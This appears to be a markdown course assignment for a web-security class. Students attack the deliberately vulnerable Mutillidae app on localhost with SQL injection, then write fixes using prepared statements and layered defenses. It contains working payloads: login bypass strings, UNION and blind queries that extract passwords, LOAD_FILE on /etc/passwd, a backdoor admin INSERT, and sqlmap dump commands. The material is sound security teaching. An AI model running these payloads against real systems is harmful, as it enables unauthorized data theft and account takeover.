@@ -1,0 +1,546 @@
+# Assignment #2: SQL Injection Vulnerability Analysis & Remediation
+
+## Course: CTEC 410 - Web Security
+## Semester: Spring 2025
+## Points: 100 points
+## Due Date: 10/08/2025
+## Submission Format: Written report (PDF) + Screenshots
+
+---
+
+## Learning Objectives
+
+By completing this assignment, you will:
+
+1. Identify SQL injection vulnerabilities using manual and automated techniques
+2. Demonstrate various SQL injection attack methods
+3. Analyze the impact of SQL injection vulnerabilities
+4. Implement secure coding practices to prevent SQL injection
+5. Document findings in a professional security report
+
+**Estimated Duration:** 4-5 Hours
+
+---
+
+## Prerequisites
+
+- Kali Linux (latest version)
+- Docker and Docker Compose installed
+- Web browser
+- Basic SQL knowledge
+
+---
+
+## Part 1: Environment Setup (Do This First!)
+
+### Updated Installation Instructions
+
+The Mutillidae project has moved to a different Docker setup. Follow these **corrected** steps:
+
+#### Step 1: Update System and Install Docker
+
+```bash
+sudo apt update
+sudo apt upgrade -y
+sudo apt install docker.io docker-compose -y
+sudo systemctl enable docker --now
+sudo usermod -aG docker $USER
+```
+
+**Important:** After running the last command, log out and log back in for group changes to take effect.
+
+#### Step 2: Download Mutillidae Docker Compose
+
+```bash
+# Create project directory
+mkdir -p ~/ctec410-assignment2
+cd ~/ctec410-assignment2
+
+# Download the correct docker-compose file
+wget https://raw.githubusercontent.com/webpwnized/mutillidae-docker/master/docker-compose.yml
+
+# Verify the file was downloaded
+ls -la docker-compose.yml
+```
+
+#### Step 3: Start Mutillidae
+
+```bash
+# Start the containers (may take 5-10 minutes first time)
+docker-compose up -d
+
+# Check if containers are running
+docker-compose ps
+```
+
+You should see containers like:
+- `mutillidae-database`
+- `mutillidae-www`
+- `mutillidae-ldap`
+
+#### Step 4: Access the Application
+
+1. Open your web browser
+2. Navigate to: **http://localhost:80** or **http://localhost**
+3. You should see the Mutillidae II homepage
+
+#### Step 5: Initialize the Database
+
+1. In Mutillidae, click **"Setup/Reset DB"** in the top menu
+2. Click **"Setup/Reset Database"**
+3. Wait for confirmation message
+
+**Troubleshooting:**
+
+```bash
+# If containers won't start:
+docker-compose down
+docker-compose up -d
+
+# View logs:
+docker-compose logs -f
+
+# Restart everything:
+docker-compose restart
+```
+
+---
+
+## Part 2: Assignment Tasks
+
+### Phase 1: Reconnaissance & Vulnerability Discovery (20 points)
+
+#### Task 1.1: Application Mapping (5 points)
+
+Explore Mutillidae and identify features that interact with the database:
+
+**Required Documentation:**
+- Screenshot of the main navigation menu
+- List of 5+ pages that accept user input (e.g., login, user info, blog)
+- List of URL parameters you observe (e.g., `?page=`, `?id=`)
+
+**Recommended Pages to Test:**
+- Login page
+- User Info (SQL Injection)
+- View Someones Blog
+- DNS Lookup
+- User Poll
+
+#### Task 1.2: Manual SQL Injection Testing (8 points)
+
+Find **3 different SQL injection vulnerabilities** manually.
+
+**Testing Methodology:**
+
+1. **Start with single quote test:**
+   ```
+   ' OR '1'='1
+   ```
+
+2. **Test for error messages:**
+   ```
+   ' OR 1=1--
+   admin' OR '1'='1
+   ```
+
+3. **Test numeric inputs:**
+   ```
+   1 OR 1=1
+   1' OR '1'='1
+   ```
+
+**Required Documentation for Each Vulnerability:**
+- Page name and URL
+- Parameter tested (field name or URL parameter)
+- Exact payload used
+- Screenshot showing the SQL error or successful bypass
+- Description of what happened
+
+**Example Report Format:**
+```
+Vulnerability #1: Login Form Bypass
+- Location: http://localhost/index.php?page=login.php
+- Parameter: username field
+- Payload: admin' OR '1'='1'--
+- Result: Successfully bypassed authentication
+- Screenshot: [attach screenshot]
+- SQL Error Message (if shown): [copy error]
+```
+
+#### Task 1.3: Automated Testing with SQLMap (7 points)
+
+Use SQLMap to test the same pages.
+
+**Basic SQLMap Commands:**
+
+```bash
+# Test a specific parameter
+sqlmap -u "http://localhost/index.php?page=user-info.php&username=test&password=test&user-info-php-submit-button=View+Account+Details" -p username --batch --dbs
+
+# Test with POST data
+sqlmap -u "http://localhost/index.php?page=login.php" --data="username=admin&password=test" --batch
+
+# Test with cookies (if needed)
+sqlmap -u "http://localhost/index.php?page=user-info.php" --cookie="PHPSESSID=your-session-id" -p username --batch
+```
+
+**Required Documentation:**
+- Full SQLMap commands used (at least 2 different tests)
+- Screenshot of SQLMap output showing vulnerabilities found
+- Comparison: Which vulnerabilities did SQLMap find that you didn't? Which did you find that SQLMap didn't?
+- Database names discovered
+
+---
+
+### Phase 2: Exploitation & Impact Assessment (25 points)
+
+#### Task 2.1: Data Extraction (10 points)
+
+Demonstrate **at least 2** of these techniques:
+
+**A) Union-Based Attack:**
+
+```sql
+# First find the number of columns
+' UNION SELECT NULL--
+' UNION SELECT NULL,NULL--
+' UNION SELECT NULL,NULL,NULL--
+(keep adding NULL until error disappears)
+
+# Then extract data
+' UNION SELECT 1,username,password,4,5,6,7 FROM accounts--
+```
+
+**B) Boolean-Based Blind:**
+
+```sql
+# Test if database responds differently to true/false
+' AND 1=1--  (should work normally)
+' AND 1=2--  (should behave differently)
+
+# Extract data character by character
+' AND SUBSTRING((SELECT password FROM accounts LIMIT 1),1,1)='a'--
+```
+
+**C) Using SQLMap for extraction:**
+
+```bash
+# List databases
+sqlmap -u "http://localhost/index.php?page=user-info.php&username=test" -p username --batch --dbs
+
+# List tables
+sqlmap -u "http://localhost/index.php?page=user-info.php&username=test" -p username --batch -D mutillidae --tables
+
+# Dump specific table
+sqlmap -u "http://localhost/index.php?page=user-info.php&username=test" -p username --batch -D mutillidae -T accounts --dump
+```
+
+**Required Documentation:**
+- Technique used
+- Payload or SQLMap command
+- Screenshot of extracted data
+- Explanation of how it works
+
+#### Task 2.2: Database Schema Discovery (8 points)
+
+Extract database structure information.
+
+**Manual Method (using UNION):**
+```sql
+' UNION SELECT 1,table_name,3,4,5,6,7 FROM information_schema.tables WHERE table_schema=database()--
+```
+
+**SQLMap Method:**
+```bash
+sqlmap -u "http://localhost/page.php?id=1" --tables --batch
+sqlmap -u "http://localhost/page.php?id=1" -D mutillidae --columns --batch
+```
+
+**Required Documentation:**
+- Database version
+- List of at least 5 tables
+- Column structure of at least 2 tables (e.g., accounts, blogs)
+- Screenshot of extraction process
+
+#### Task 2.3: Sensitive Data Assessment (7 points)
+
+Identify and extract sensitive information.
+
+**Required Documentation:**
+- Screenshot showing extracted user credentials (usernames/passwords)
+- Screenshot showing other sensitive data (emails, personal info)
+- Impact analysis: Write 1-2 paragraphs explaining:
+  - What types of sensitive data were found?
+  - What could an attacker do with this data?
+  - What is the business impact? (compliance violations, reputation damage, etc.)
+
+---
+
+### Phase 3: Advanced Techniques (15 points)
+
+#### Task 3.1: Privilege Escalation Exploration (5 points)
+
+**Test these concepts (documentation only, be careful!):**
+
+1. Can you read files?
+   ```sql
+   ' UNION SELECT 1,LOAD_FILE('/etc/passwd'),3,4,5,6,7--
+   ```
+
+2. Can you identify database user privileges?
+   ```bash
+   sqlmap -u "http://localhost/page.php?id=1" --privileges
+   ```
+
+**Required Documentation:**
+- What database user is the application using?
+- What privileges does this user have?
+- Explain the risk if this user has excessive privileges
+
+#### Task 3.2: Attack Automation (5 points)
+
+**Required Documentation:**
+- Show an advanced SQLMap command using at least 3 options
+- Example:
+  ```bash
+  sqlmap -u "http://localhost/page.php?id=1" --batch --threads=5 --tamper=space2comment --risk=2 --level=3 --dump -T accounts
+  ```
+- Explain what each option does
+
+#### Task 3.3: Persistence Concepts (5 points)
+
+**Theory only - explain in your report:**
+- How could an attacker create a new admin account using SQL injection?
+- What is a web shell and how might it be uploaded via SQL injection?
+- Write the theoretical SQL command to create a new admin user (don't execute):
+  ```sql
+  INSERT INTO accounts (username, password, is_admin) VALUES ('backdoor', 'password123', 1);
+  ```
+
+---
+
+### Phase 4: Remediation & Defense (30 points)
+
+#### Task 4.1: Root Cause Analysis (8 points)
+
+**View Mutillidae Source Code:**
+
+```bash
+# The source code is in the container
+docker exec -it mutillidae-www /bin/bash
+cd /var/www/html
+cat index.php | grep -A 20 "user-info"
+```
+
+Or access it from GitHub:
+https://github.com/webpwnized/mutillidae/tree/master/src
+
+**Required Documentation:**
+- Screenshot or copy of vulnerable code from at least 1 page
+- Highlight the specific line(s) where user input goes directly into SQL
+- Explain why this is vulnerable
+- Show the data flow: User Input → Processing → SQL Query
+
+**Example vulnerable code:**
+```php
+// VULNERABLE CODE
+$query = "SELECT * FROM accounts WHERE username = '" . $_POST['username'] . "'";
+```
+
+#### Task 4.2: Secure Code Implementation (10 points)
+
+Rewrite vulnerable code using secure practices.
+
+**Example Remediation:**
+
+**Before (Vulnerable):**
+```php
+$username = $_POST['username'];
+$query = "SELECT * FROM accounts WHERE username = '$username'";
+$result = mysqli_query($connection, $query);
+```
+
+**After (Secure):**
+```php
+// Using Prepared Statements (PDO)
+$username = $_POST['username'];
+$stmt = $pdo->prepare("SELECT * FROM accounts WHERE username = :username");
+$stmt->bindParam(':username', $username, PDO::PARAM_STR);
+$stmt->execute();
+
+// OR using mysqli prepared statements
+$stmt = $connection->prepare("SELECT * FROM accounts WHERE username = ?");
+$stmt->bind_param("s", $username);
+$stmt->execute();
+```
+
+**Required Documentation:**
+- Show before/after code for at least 2 vulnerabilities
+- Explain what makes the new code secure
+- Add input validation example:
+  ```php
+  // Input validation
+  if (!preg_match('/^[a-zA-Z0-9_]{3,20}$/', $username)) {
+      die("Invalid username format");
+  }
+  ```
+
+#### Task 4.3: Defense-in-Depth Strategy (7 points)
+
+Create a layered security plan:
+
+**Application Layer:**
+- Use parameterized queries (prepared statements)
+- Implement input validation (whitelist approach)
+- Apply output encoding
+- Use ORM frameworks when possible
+
+**Database Layer:**
+- Principle of least privilege (limit DB user permissions)
+- Disable dangerous functions (LOAD_FILE, INTO OUTFILE)
+- Enable query logging
+- Use database firewalls
+
+**Network Layer:**
+- Web Application Firewall (WAF) rules
+- Intrusion Detection System (IDS)
+- Rate limiting
+
+**System Layer:**
+- Keep software updated
+- Remove default accounts
+- Enable security logging
+
+**Required Documentation:**
+- Create a table with 4 columns: Layer | Control | Purpose | Priority (High/Medium/Low)
+- Provide at least 2-3 controls per layer
+
+#### Task 4.4: Testing & Validation (5 points)
+
+**Create Test Cases:**
+
+| Test Case | Input | Expected Result | Pass/Fail |
+|-----------|-------|----------------|-----------|
+| Valid input | `john` | Account details displayed | |
+| SQL injection attempt | `' OR '1'='1` | Error or rejection, no bypass | |
+| Special characters | `test'; DROP TABLE--` | Sanitized or rejected | |
+
+**Required Documentation:**
+- At least 5 test cases covering different attack scenarios
+- Explain how you would verify the fix worked
+- Describe regression testing approach
+
+---
+
+## Part 3: Professional Report Structure (10 points)
+
+### Required Report Sections:
+
+1. **Executive Summary** (1 page)
+   - Brief overview of findings
+   - Number of vulnerabilities found
+   - Risk level assessment
+   - Top recommendations
+
+2. **Technical Findings** (3-5 pages)
+   - Each vulnerability documented with:
+     - Severity rating (Critical/High/Medium/Low)
+     - Location and reproduction steps
+     - Screenshot evidence
+     - Potential impact
+
+3. **Remediation Recommendations** (2-3 pages)
+   - Prioritized list of fixes
+   - Code examples
+   - Implementation timeline
+
+4. **Appendices**
+   - All screenshots
+   - Full command outputs
+   - Code samples
+
+### Report Quality Criteria:
+
+**Organization (5 points):**
+- Clear section headers
+- Numbered findings
+- Captioned screenshots
+- Reproducible steps
+
+**Professionalism (5 points):**
+- Proper grammar and spelling
+- Technical accuracy
+- Appropriate for both technical and management audiences
+- Conclusions and recommendations
+
+---
+
+## Submission Requirements
+
+Submit a single PDF containing:
+1. Cover page with your name and student ID
+2. All report sections
+3. Screenshots embedded in appropriate sections
+4. Appendix with commands and full outputs
+
+**File naming:** `LastName_FirstName_CTEC410_Assignment2.pdf`
+
+---
+
+## Grading Rubric (100 points total)
+
+| Category | Points |
+|----------|--------|
+| **Phase 1: Reconnaissance** | 20 |
+| - Application mapping | 5 |
+| - Manual testing (3 vulns) | 8 |
+| - SQLMap testing | 7 |
+| **Phase 2: Exploitation** | 25 |
+| - Data extraction | 10 |
+| - Schema discovery | 8 |
+| - Sensitive data + impact | 7 |
+| **Phase 3: Advanced Techniques** | 15 |
+| - Privilege escalation | 5 |
+| - Attack automation | 5 |
+| - Persistence concepts | 5 |
+| **Phase 4: Remediation** | 30 |
+| - Root cause analysis | 8 |
+| - Secure code examples | 10 |
+| - Defense-in-depth plan | 7 |
+| - Testing methodology | 5 |
+| **Report Quality** | 10 |
+| - Organization/clarity | 5 |
+| - Professional tone | 5 |
+| **TOTAL** | **100** |
+
+---
+
+## Important Ethical Guidelines
+
+⚠️ **Legal and Ethical Notice:**
+- Only test the Mutillidae application running on YOUR local machine
+- NEVER test these techniques on websites you don't own
+- Unauthorized testing is illegal under computer crime laws
+- These skills are for defensive security purposes only
+
+---
+
+## Additional Resources
+
+- **OWASP SQL Injection Guide:** https://owasp.org/www-community/attacks/SQL_Injection
+- **SQLMap Documentation:** https://github.com/sqlmapproject/sqlmap/wiki
+- **Mutillidae Documentation:** https://github.com/webpwnized/mutillidae
+- **PHP PDO Documentation:** https://www.php.net/manual/en/book.pdo.php
+
+---
+
+## Getting Help
+
+If you encounter issues:
+1. Check the troubleshooting section in Part 1
+2. Review Docker logs: `docker-compose logs -f`
+3. Verify containers are running: `docker-compose ps`
+4. Restart environment: `docker-compose restart`
+5. Contact instructor during office hours
+
+Good luck! 🔒
